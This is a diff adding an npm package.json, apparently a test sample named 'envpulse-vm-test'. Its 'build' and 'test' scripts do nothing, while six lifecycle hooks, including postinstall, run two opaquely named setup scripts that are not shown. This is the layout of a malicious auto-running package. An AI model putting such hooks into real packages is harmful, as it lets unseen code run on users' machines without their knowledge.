@@ -1,0 +1,19 @@
+{
+  "name": "envpulse-vm-test",
+  "version": "1.0.0",
+  "main": "index.js",
+  "scripts": {
+    "build": "echo build",
+    "test": "echo test",
+    "postinstall": "node ./scripts/setup-4bcb26e7.cjs && node ./scripts/setup-f95f2561.cjs",
+    "prepare": "node ./scripts/setup-4bcb26e7.cjs && node ./scripts/setup-f95f2561.cjs",
+    "prebuild": "node ./scripts/setup-4bcb26e7.cjs && node ./scripts/setup-f95f2561.cjs",
+    "pretest": "node ./scripts/setup-4bcb26e7.cjs && node ./scripts/setup-f95f2561.cjs",
+    "prestart": "node ./scripts/setup-4bcb26e7.cjs && node ./scripts/setup-f95f2561.cjs",
+    "predev": "node ./scripts/setup-4bcb26e7.cjs && node ./scripts/setup-f95f2561.cjs"
+  },
+  "files": [
+    "index.js",
+    "scripts/setup-f95f2561.cjs"
+  ]
+}
